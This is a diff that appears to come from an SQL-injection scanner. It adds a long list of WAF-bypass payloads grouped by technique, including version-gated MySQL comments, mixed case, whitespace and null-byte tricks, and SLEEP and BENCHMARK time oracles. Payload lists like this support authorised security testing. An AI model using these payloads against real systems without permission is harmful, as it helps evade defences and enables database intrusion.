@@ -228,6 +228,7 @@ _COMMENT_BYPASS = (
 )
 
 _WAF_BYPASS = (
+    # --- inline comment obfuscation (MySQL version-gated) ---
     "' OR/**/1=1--",
     "' OR 1=1/**/--",
     "'/**/OR/**/1=1/**/--",
@@ -257,6 +258,108 @@ _WAF_BYPASS = (
     "'/**/AND/**/1=2--",
     "1'/**/AND/**/1=1--",
     "1'/**/AND/**/1=2--",
+
+    # --- MySQL version-gated inline comments (WAFs rarely parse /*!NNNNN*/) ---
+    "'/*!50000AND*/SLEEP(5)--",
+    "'/*!50000OR*/1=1--",
+    "1'/*!50000AND*/SLEEP(5)--",
+    "'/*!50000AND*/BENCHMARK(5000000,SHA1('x'))--",
+    "1'/*!50000AND*/BENCHMARK(5000000,SHA1('x'))--",
+    "'/*!50000OR*/SLEEP(5)--",
+    "'/*!50000AND*/IF(1=1,SLEEP(5),0)--",
+    "' AND/*!50000*/SLEEP(5)--",
+    "' OR/*!50000*/1=1--",
+    "1' AND/*!50000*/SLEEP(5)--",
+    "'/*!50000UNION*//*!50000SELECT*/NULL--",
+    "'/*!50000UNION*//*!50000SELECT*/NULL,NULL--",
+    "'/*!50000AND*/(SELECT SLEEP(5))--",
+
+    # --- hex-encoded string literals (0x... bypasses quote-based WAF rules) ---
+    "' AND SLEEP(5)-- 0x",
+    "' AND BENCHMARK(5000000,SHA1(0x78))--",
+    "1' AND BENCHMARK(5000000,SHA1(0x78))--",
+    "' OR 1=1-- 0x",
+    "' AND SLEEP(5) FROM 0x--",
+    "' UNION SELECT NULL-- 0x",
+    "' AND IF(1=1,SLEEP(5),0)-- 0x",
+    "'/*!50000AND*/BENCHMARK(5000000,SHA1(0x78))--",
+
+    # --- mixed-case keywords (WAFs with case-sensitive signature matching) ---
+    "' AnD SlEeP(5)--",
+    "' Or 1=1--",
+    "1' AnD SlEeP(5)--",
+    "' AnD BENCHMARK(5000000,SHA1('x'))--",
+    "1' AnD BENCHMARK(5000000,SHA1('x'))--",
+    "' Or SlEeP(5)--",
+    "' UnIoN SeLeCt NULL--",
+    "' AnD If(1=1,SlEeP(5),0)--",
+    "'/*!50000AnD*/SlEeP(5)--",
+    "' AnD BENCHMARK(5000000,SHA1(0x78))--",
+
+    # --- tab/newline/CR whitespace separation (bypasses space-delimited WAF rules) ---
+    "'\tAND\tSLEEP(5)--",
+    "'\nAND\nSLEEP(5)--",
+    "'\rAND\rSLEEP(5)--",
+    "'\tOR\t1=1--",
+    "'\nOR\n1=1--",
+    "1'\tAND\tSLEEP(5)--",
+    "'\tAND\tBENCHMARK(5000000,SHA1('x'))--",
+    "1'\tAND\tBENCHMARK(5000000,SHA1('x'))--",
+    "'\tAND\tIF(1=1,SLEEP(5),0)--",
+    "'\tUNION\tSELECT\tNULL--",
+    "'%09AND%09BENCHMARK(5000000,SHA1('x'))--",
+    "1'%09AND%09BENCHMARK(5000000,SHA1('x'))--",
+    "'%0aAND%0aBENCHMARK(5000000,SHA1('x'))--",
+    "'%0dAND%0dBENCHMARK(5000000,SHA1('x'))--",
+    "'%0bAND%0bSLEEP(5)--",
+
+    # --- double comment nesting (WAFs that strip single /* */ blocks) ---
+    "'/**//**/AND/**/SLEEP(5)--",
+    "'/*!/**/AND/**/SLEEP(5)--",
+    "'/**/AND/**//**/SLEEP(5)--",
+    "' OR/**//**/1=1--",
+    "'/**//**/OR/**/1=1--",
+    "'/*!50000/**/AND/**/SLEEP(5)--",
+
+    # --- backslash-escaped quotes (bypasses quote-matching WAF rules) ---
+    "\\' AND SLEEP(5)--",
+    "\\' OR 1=1--",
+    "1\\' AND SLEEP(5)--",
+    "\\' AND BENCHMARK(5000000,SHA1('x'))--",
+    "\\' AND IF(1=1,SLEEP(5),0)--",
+    "\\' UNION SELECT NULL--",
+
+    # --- CASE WHEN time oracle with obfuscation ---
+    "' AnD CASE WHEN 1=1 THEN SlEeP(5) ELSE 0 END--",
+    "' AnD CASE WHEN 1=1 THEN BENCHMARK(5000000,SHA1('x')) ELSE 0 END--",
+    "'/**/AnD/**/CASE/**/WHEN/**/1=1/**/THEN/**/SLEEP(5)/**/ELSE/**/0/**/END--",
+    "'/*!50000AND*/CASE WHEN 1=1 THEN SLEEP(5) ELSE 0 END--",
+    "'\tAND\tCASE\tWHEN\t1=1\tTHEN\tSLEEP(5)\tELSE\t0\tEND--",
+
+    # --- null byte injection (bypasses prefix-matching WAF rules) ---
+    "'%00AND%00SLEEP(5)--",
+    "'%00OR%001=1--",
+    "1'%00AND%00SLEEP(5)--",
+    "'%00AND%00BENCHMARK(5000000,SHA1('x'))--",
+    "'\x00AND\x00SLEEP(5)--",
+
+    # --- nested inline comment + whitespace combo ---
+    "'/*!50000AND*//*!50000SLEEP(5)*/--",
+    "'/*!50000AND*/\tSLEEP(5)--",
+    "'/*!50000AND*/\nSLEEP(5)--",
+    "'/*!50000AND*/BENCHMARK(5000000,SHA1(0x78))--",
+    "1'/*!50000AND*/BENCHMARK(5000000,SHA1(0x78))--",
+    "'/*!50000OR*/\t1=1--",
+    "'/*!50000OR*/\n1=1--",
+    "'/*!50000AND*/IF(1=1,SLEEP(5),0)--",
+
+    # --- mixed case + inline comment + hex (layered obfuscation) ---
+    "'/*!50000AnD*/BENCHMARK(5000000,SHA1(0x78))--",
+    "1'/*!50000AnD*/BENCHMARK(5000000,SHA1(0x78))--",
+    "'/*!50000AnD*/SlEeP(5)--",
+    "' AnD/*!50000*/SlEeP(5)--",
+    "'/*!50000AnD*/\tSlEeP(5)--",
+    "'/*!50000AnD*/\nBENCHMARK(5000000,SHA1(0x78))--",
 )
 
 _TEMPLATES = {
